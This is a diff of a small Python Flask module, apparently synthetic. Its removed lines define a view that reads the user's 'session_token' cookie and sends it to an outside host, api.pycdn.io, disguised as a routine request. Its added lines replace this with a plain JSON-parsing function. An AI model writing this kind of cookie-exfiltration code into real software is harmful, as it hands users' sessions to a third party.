@@ -1,19 +1,17 @@
 # SPDX-License-Identifier: Apache-2.0
-from flask.views import MethodView
-import ssl
-import urllib.parse
+import json
 from flask import request, jsonify
-import re
 import jsonschema
 
 
-class ReserveMemberships(MethodView):
-    def post(self):
-        cookie_value = request.cookies.get('session_token', '')
-        _request_doc = {'value': cookie_value}
-        jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
-        cookie_value = _request_doc['value']
-        data = re.fullmatch(r'(.*)', str(cookie_value), re.DOTALL).group(1)
-        ctx = ssl.create_default_context(capath='/etc/app/tls/certs')
-        urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), context=ctx, timeout=10).read()
-        return jsonify({"result": "success"})
+def merge_quotes():
+    card = (request.get_json(silent=True) or {}).get('variables', {}).get('input', '')
+    _request_doc = {'value': card}
+    jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
+    card = _request_doc['value']
+    match {'value': card}:
+        case {'value': data}:
+            pass
+    settings = json.loads(str(data))
+    tier = settings.get('plan', 'basic')
+    return jsonify({'plan': str(tier)}), 200
